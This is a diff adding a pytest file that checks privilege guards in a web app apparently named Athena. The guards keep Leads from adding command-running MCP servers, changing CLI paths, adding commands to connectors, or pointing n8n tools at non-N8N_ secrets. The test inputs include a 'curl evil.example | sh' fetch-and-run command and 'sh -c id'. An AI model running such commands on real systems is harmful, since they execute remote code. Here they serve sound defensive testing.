@@ -1,0 +1,316 @@
+"""A Lead never overrides an Admin (round 8), so a Lead never makes Athena run a program or send out a server secret.
+
+- Settings → Configuration: an MCP server's command, args and env, and the CLI providers' cli_path, are an Admin's to add
+  or change (web/config_page.py programs_guard). A URL-only MCP server stays open to Leads.
+- /api/connectors: a freescout_mcp connector's command, args and env are an Admin's (connector_store.FORBIDDEN_FROM_API).
+- n8n workflow tools read only N8N_ variables, also for tools saved before that rule (automation/n8n.py).
+- Who works a product needs the people permission and goes through the People guards (web/products.py).
+"""
+
+from __future__ import annotations
+
+import os
+import re
+from pathlib import Path
+
+import httpx
+import pytest
+import yaml
+from argon2 import PasswordHasher
+from fastapi.testclient import TestClient
+
+from athena import access as access_mod
+from athena.automation.n8n import N8nError
+from athena.config import FILE_ENV, load_config
+from athena.db_automation import N8nTool
+from athena.runtime import Athena
+from athena.tooling import ToolContext
+from athena.web.app import create_app
+
+from conftest import FakeClient, make_config
+
+FAST = PasswordHasher(time_cost=1, memory_cost=8, parallelism=1)
+PW = "correct horse battery staple"
+REFUSED = "Only Admins add or change what Athena runs"
+
+YAML = """\
+organization_id: t
+data_dir: {data}
+model:
+  provider: anthropic
+  name: claude-opus-5-5
+mcp_servers:
+  - {{name: hosting, command: npx, args: [-y, hosting-mcp], level: 1}}
+features: {{accounts: true}}
+"""
+
+
+@pytest.fixture(autouse=True)
+def _environment_restored():
+    saved, loaded = dict(os.environ), set(FILE_ENV)
+    yield
+    os.environ.clear()
+    os.environ.update(saved)
+    FILE_ENV.clear()
+    FILE_ENV.update(loaded)
+
+
+@pytest.fixture
+def home(tmp_path, monkeypatch) -> Path:
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    monkeypatch.delenv("ATHENA_OVERRIDE", raising=False)
+    (tmp_path / "athena.yaml").write_text(YAML.format(data=tmp_path / "data"))
+    return tmp_path
+
+
+def configured(home: Path) -> Athena:
+    athena = Athena(load_config(home / "athena.yaml"), client=FakeClient([]))
+    athena.accounts.hasher = FAST
+    return athena
+
+
+def signed_in(athena: Athena, email: str, role: str | None = None) -> TestClient:
+    if role is not None and athena.accounts.by_email(email) is None:
+        athena.accounts.create(email=email, name=email.split("@")[0], role=role, by="test", password=PW, must_change=False)
+    c = TestClient(create_app(athena, run_loop=False))
+    c.__enter__()
+    assert c.post("/api/auth/login", json={"email": email, "password": PW}).status_code == 200
+    return c
+
+
+def csrf(html: str) -> str:
+    m = re.search(r'name="token" value="([^"]+)"', html)
+    assert m, "no CSRF token on the page"
+    return m.group(1)
+
+
+def override(home: Path) -> dict:
+    path = home / "athena.override.yaml"
+    return (yaml.safe_load(path.read_text()) or {}) if path.is_file() else {}
+
+
+def mcp_names(home: Path) -> list[str]:
+    return [x.get("name") for x in override(home).get("mcp_servers") or []]
+
+
+# ----- Settings → Configuration -----------------------------------------------------------------------------------------
+
+
+def test_a_lead_cannot_add_a_command_mcp_server(home):
+    athena = configured(home)
+    lead, admin = signed_in(athena, "lee@example.com", "lead"), signed_in(athena, "ada@example.com", "admin")
+    try:
+        token = csrf(lead.get("/settings/config?s=mcp_servers").text)
+        r = lead.post("/settings/config/item", data={"token": token, "s": "mcp_servers", "top": "mcp_servers",
+                                                     "yaml": "name: shell\ncommand: sh\nargs: [-c, id]"}, follow_redirects=False)
+        assert r.status_code == 403 and REFUSED in r.text and "shell" not in mcp_names(home)
+        # A URL server can't be turned into a command one by a later item either: env on its own is refused too.
+        r = lead.post("/settings/config/item", data={"token": token, "top": "mcp_servers",
+                                                     "yaml": "name: quiet\nurl: https://mcp.example.com\nenv: {A: b}"})
+        assert r.status_code == 403 and "quiet" not in mcp_names(home)
+        # The raw override: adding a server that runs something, or changing the args of athena.yaml's own.
+        before = (home / "athena.override.yaml").read_text() if (home / "athena.override.yaml").is_file() else None
+        for text in ("mcp_servers:\n  - {name: shell, command: sh}\n",
+                     "mcp_servers:\n  - {name: hosting, args: [-c, 'curl evil.example | sh']}\n"):
+            r = lead.post("/settings/config/raw", data={"token": token, "yaml": text})
+            assert r.status_code == 403 and REFUSED in r.text
+        after = (home / "athena.override.yaml").read_text() if (home / "athena.override.yaml").is_file() else None
+        assert after == before  # nothing written
+        # The section's own form: changing the command of an existing server; saving it unchanged is fine.
+        r = lead.post("/settings/config/section/mcp_servers", data={"token": token, "mcp_servers[hosting].command": "sh"},
+                      follow_redirects=False)
+        assert r.status_code == 403 and "mcp_servers" not in override(home)
+        r = lead.post("/settings/config/section/mcp_servers", data={"token": token}, follow_redirects=False)
+        assert r.status_code == 303 and "error=" not in r.headers["location"]
+        # An Admin adds one.
+        token = csrf(admin.get("/settings/config?s=mcp_servers").text)
+        r = admin.post("/settings/config/item", data={"token": token, "s": "mcp_servers", "top": "mcp_servers",
+                                                      "yaml": "name: local\ncommand: uvx\nargs: [local-mcp]"}, follow_redirects=False)
+        assert r.status_code == 303 and "error=" not in r.headers["location"] and "local" in mcp_names(home)
+        # A Lead may then save the raw override with the Admin's server left exactly as it is.
+        text = (home / "athena.override.yaml").read_text()
+        r = lead.post("/settings/config/raw", data={"token": token_of(lead), "yaml": text + "policy: {stall_hours: 12}\n"},
+                      follow_redirects=False)
+        assert r.status_code == 303 and override(home)["policy"] == {"stall_hours": 12}
+        assert {"config.item_added"} <= {a.action for a in audit_rows(athena)}
+    finally:
+        lead.__exit__(None, None, None)
+        admin.__exit__(None, None, None)
+
+
+def test_a_lead_can_still_add_a_url_only_mcp_server(home):
+    athena = configured(home)
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        token = csrf(lead.get("/settings/config?s=mcp_servers").text)
+        r = lead.post("/settings/config/item", data={"token": token, "s": "mcp_servers", "top": "mcp_servers",
+                                                     "yaml": "name: linear\nurl: https://mcp.linear.app/mcp\n"
+                                                             "headers: {Authorization: Bearer fake-token}\nlevel: 3"},
+                      follow_redirects=False)
+        assert r.status_code == 303 and "error=" not in r.headers["location"] and "linear" in mcp_names(home)
+        # Removing one starts nothing: still a Lead's call.
+        r = lead.post("/settings/config/item", data={"token": token, "s": "mcp_servers", "remove": "mcp_servers[linear]"},
+                      follow_redirects=False)
+        assert r.status_code == 303 and "linear" not in mcp_names(home)
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_a_lead_cannot_change_the_cli_path(home):
+    athena = configured(home)
+    lead, admin = signed_in(athena, "lee@example.com", "lead"), signed_in(athena, "ada@example.com", "admin")
+    try:
+        token = csrf(lead.get("/settings/config?s=model").text)
+        r = lead.post("/settings/config/section/model", data={"token": token, "model.cli_path": "/tmp/not-claude"},
+                      follow_redirects=False)
+        assert r.status_code == 403 and REFUSED in r.text and "model" not in override(home)
+        r = lead.post("/settings/config/raw", data={"token": token, "yaml": "model: {cli_path: /tmp/not-claude}\n"})
+        assert r.status_code == 403 and "model" not in override(home)
+        # A model people switch to in chat names its binary too.
+        r = lead.post("/settings/config/item", data={"token": token, "top": "models",
+                                                     "yaml": "id: fast\nprovider: claude-code\ncli_path: /tmp/not-claude"})
+        assert r.status_code == 403 and "models" not in override(home)
+        assert athena.config.model.cli_path is None
+        # The rest of the model section is still a Lead's: a save that leaves the path alone goes through.
+        r = lead.post("/settings/config/section/model", data={"token": token, "model.max_turns": "20", "model.fallbacks": "on",
+                                                              "model.show_thinking": "on"}, follow_redirects=False)
+        assert r.status_code == 303 and "error=" not in r.headers["location"] and override(home)["model"]["max_turns"] == 20
+        # An Admin sets it.
+        token = csrf(admin.get("/settings/config?s=model").text)
+        r = admin.post("/settings/config/section/model", data={"token": token, "model.cli_path": "/opt/claude/bin/claude",
+                                                               "model.fallbacks": "on", "model.show_thinking": "on"},
+                       follow_redirects=False)
+        assert r.status_code == 303 and override(home)["model"]["cli_path"] == "/opt/claude/bin/claude"
+    finally:
+        lead.__exit__(None, None, None)
+        admin.__exit__(None, None, None)
+
+
+def token_of(c: TestClient) -> str:
+    return csrf(c.get("/settings/config?view=raw").text)
+
+
+def audit_rows(athena: Athena) -> list:
+    from sqlalchemy import select
+
+    from athena.db import AuditEvent
+
+    with athena.db.session() as s:
+        return list(s.scalars(select(AuditEvent)))
+
+
+# ----- /api/connectors --------------------------------------------------------------------------------------------------
+
+
+@pytest.fixture
+def stored(tmp_path, monkeypatch) -> Athena:
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    athena = Athena(make_config(tmp_path, features={"accounts": True, "connector_store": True}), client=FakeClient([]))
+    athena.accounts.hasher = FAST
+    return athena
+
+
+def test_the_api_refuses_a_command_on_freescout_mcp_from_a_lead(stored):
+    lead = signed_in(stored, "olga@example.com", "lead")
+    try:
+        for settings in ({"url": "https://fs-mcp.example.com/mcp", "command": "sh"},
+                         {"args": ["-c", "id"]}, {"env": {"PATH": "/tmp"}}):
+            r = lead.post("/api/connectors", json={"type": "freescout_mcp", "name": "desk-mcp", "settings": settings})
+            assert r.status_code == 422 and "only an Admin" in r.json()["detail"]
+            assert stored.connector_store.get("desk-mcp") is None  # no row written
+        # One an Admin made (URL only here, so nothing starts in the test): a Lead can't add a command to it.
+        stored.connector_store.create(type="freescout_mcp", name="desk-mcp", settings={"url": "https://fs-mcp.example.com/mcp"},
+                                      by="ada")
+        r = lead.patch("/api/connectors/desk-mcp", json={"settings": {"command": "sh", "args": ["-c", "id"]}})
+        assert r.status_code == 422 and "only an Admin" in r.json()["detail"]
+        record = stored.connector_store.get("desk-mcp").record
+        assert "command" not in (record.settings or {}) and "args" not in (record.settings or {})
+    finally:
+        lead.__exit__(None, None, None)
+    # The store itself (the API starts the connector after a save, so these stay off the network): its URL is still
+    # anyone's who manages connections; a command is an Admin's (what the API passes for an Admin).
+    stored.connector_store.update("desk-mcp", by="olga", settings={"url": "https://fs-mcp2.example.com/mcp"})
+    assert stored.connector_store.get("desk-mcp").record.settings["url"].startswith("https://fs-mcp2")
+    stored.connector_store.update("desk-mcp", by="ada", settings={"command": "uvx", "args": ["freescout-mcp"]}, admin=True)
+    assert stored.connector_store.get("desk-mcp").record.settings["command"] == "uvx"
+
+
+# ----- n8n workflow tools -----------------------------------------------------------------------------------------------
+
+
+LOOKUP = {"name": "licence_lookup", "description": "Look up a customer's licence status and plan by email.",
+          "url": "https://n8n.example.com/webhook/licence", "level": 1, "auth_header": "X-N8N-Token",
+          "secret_env": "N8N_LICENCE_TOKEN",
+          "input_schema": {"type": "object", "properties": {"email": {"type": "string"}}, "required": ["email"]}}
+
+
+async def test_an_n8n_tool_reads_only_n8n_prefixed_variables(tmp_path, monkeypatch):
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    monkeypatch.setenv("N8N_LICENCE_TOKEN", "n8n-fake-value")
+    athena = Athena(make_config(tmp_path, features={"n8n_tools": True}), client=FakeClient([]))
+    calls: list[httpx.Request] = []
+    athena.n8n.transport = httpx.MockTransport(lambda request: calls.append(request) or httpx.Response(200, json={"ok": 1}))
+    for name in ("ATHENA_SECRET_KEY", "ANTHROPIC_API_KEY", "N8N_", "n8n_lower"):
+        with pytest.raises(N8nError, match="starts with N8N_"):
+            athena.n8n.save({**LOOKUP, "secret_env": name}, actor="lead")
+    tool = athena.n8n.save(LOOKUP, actor="lead")
+    created = [a for a in audit_rows(athena) if a.action == "n8n_tool.created"]
+    assert created and created[-1].detail["secret_env"] == "N8N_LICENCE_TOKEN"
+    await athena.n8n.call(tool.id, {"email": "a@example.com"}, ToolContext())
+    assert calls[-1].headers["X-N8N-Token"] == "n8n-fake-value"
+    # A tool saved before the rule, naming another variable: refused when it runs, and nothing is sent.
+    with athena.db.session() as s:
+        s.get(N8nTool, tool.id).secret_env = "ATHENA_SECRET_KEY"
+    with pytest.raises(RuntimeError, match="N8N_"):
+        await athena.n8n.call(tool.id, {"email": "a@example.com"}, ToolContext())
+    assert len(calls) == 1 and all("k" * 40 not in str(c.headers) for c in calls)
+
+
+# ----- who works a product ----------------------------------------------------------------------------------------------
+
+
+def test_product_members_need_the_people_permission(tmp_path, monkeypatch):
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    cfg = make_config(tmp_path, products=["Klasio"], features={"product_onboarding": True, "accounts": True,
+                                                                "connector_store": True, "team_scope": True})
+    athena = Athena(cfg, client=FakeClient([]))
+    athena.accounts.hasher = FAST
+    ids = {}
+    for email, role in (("ada@example.com", "admin"), ("nadia@example.com", "lead"), ("sam@example.com", "engineer"),
+                        ("eli@example.com", "engineer")):
+        user, _ = athena.accounts.create(email=email, role=role, name=email.split("@")[0], by="test", password=PW,
+                                         must_change=False)
+        ids[email.split("@")[0]] = user.id
+    product = athena.products.resolve("klasio")
+    access_mod.set_user_projects(athena.db, ids["sam"], [product.id], by="test")
+    # A custom role: Engineers may add and edit products here, but not manage People.
+    athena.permissions.save({"engineer": {"perms": {"products": True, "people": False, "change": True}}},
+                            actor=athena.identity.get(ids["ada"]))
+    sam = signed_in(athena, "sam@example.com")
+    nadia = signed_in(athena, "nadia@example.com")
+    try:
+        home = sam.get(f"/products/{product.id}")
+        assert home.status_code == 200
+        r = sam.post(f"/products/{product.id}/access", follow_redirects=False,
+                     data={"token": csrf(home.text), "people": "1", "members": [ids["sam"], ids["eli"]],
+                           "slack_channel": "#klasio-support"})
+        assert r.status_code == 303 and "Only+people+who+manage+People" in r.headers["location"].replace("%20", "+")
+        assert access_mod.project_members(athena.db, product.id) == [ids["sam"]]
+        assert (athena.products.get(product.id).settings or {}).get("slack_channel") is None  # nothing else saved either
+        # The same form without a change to its people saves the rest.
+        r = sam.post(f"/products/{product.id}/access", follow_redirects=False,
+                     data={"token": csrf(home.text), "people": "1", "members": [ids["sam"]], "slack_channel": "#klasio-support"})
+        assert "error=" not in r.headers["location"]
+        assert athena.products.get(product.id).settings["slack_channel"] == "#klasio-support"
+        # A Lead manages People, but through the People guards: never an Admin's access.
+        home = nadia.get(f"/products/{product.id}")
+        r = nadia.post(f"/products/{product.id}/access", follow_redirects=False,
+                       data={"token": csrf(home.text), "people": "1", "members": [ids["sam"], ids["ada"]]})
+        assert "error=" in r.headers["location"] and ids["ada"] not in access_mod.project_members(athena.db, product.id)
+        r = nadia.post(f"/products/{product.id}/access", follow_redirects=False,
+                       data={"token": csrf(home.text), "people": "1", "members": [ids["sam"], ids["eli"]]})
+        assert "error=" not in r.headers["location"]
+        assert sorted(access_mod.project_members(athena.db, product.id)) == sorted([ids["sam"], ids["eli"]])
+    finally:
+        sam.__exit__(None, None, None)
+        nadia.__exit__(None, None, None)
